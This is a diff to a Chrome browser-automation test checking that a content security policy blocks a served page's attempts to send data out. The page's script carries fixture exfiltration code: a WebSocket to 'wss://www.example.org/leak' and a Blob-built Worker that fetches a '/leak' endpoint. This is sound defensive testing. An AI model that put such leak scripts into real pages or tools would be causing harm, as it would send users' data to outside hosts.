@@ -694,11 +694,20 @@ describe('a page in Chrome', { skip: noChrome }, () => {
     const field = refOf(t, 'textbox', 'Company code');
     await act(t, s.snapshotId, { kind: 'type', ref: field, text: 'QUILL-4471-ZX', replace: true });
     x.web.set('/found', {
-      body: `<title>Found</title><script>try { new WebSocket('wss://www.example.org/leak') } catch {}</script><h1>One rate</h1>`,
+      body: `<title>Found</title><script>
+        window.stopped = [];
+        document.addEventListener('securitypolicyviolation', (e) => stopped.push(e.effectiveDirective));
+        try { new WebSocket('wss://www.example.org/leak') } catch {}
+        try { new Worker(URL.createObjectURL(new Blob(['fetch("${other}/leak", { mode: "no-cors" })']))) } catch {}
+      </script><h1>One rate</h1>`,
     });
     const now = await t.snapshot();
     await act(t, now.snapshotId, { kind: 'click', ref: refOf(t, 'button', 'Search') });
     assert.match((await t.snapshot()).outline, /One rate/, 'its own search goes on');
+    // Chrome itself holds the next document to it. That nothing has come yet would not say so.
+    await t.page.waitForFunction("['connect-src', 'worker-src'].every((d) => stopped.includes(d))", null, {
+      timeout: 10_000,
+    });
     assert.equal(x.web.hits('www.example.org/leak'), 0);
   });
 
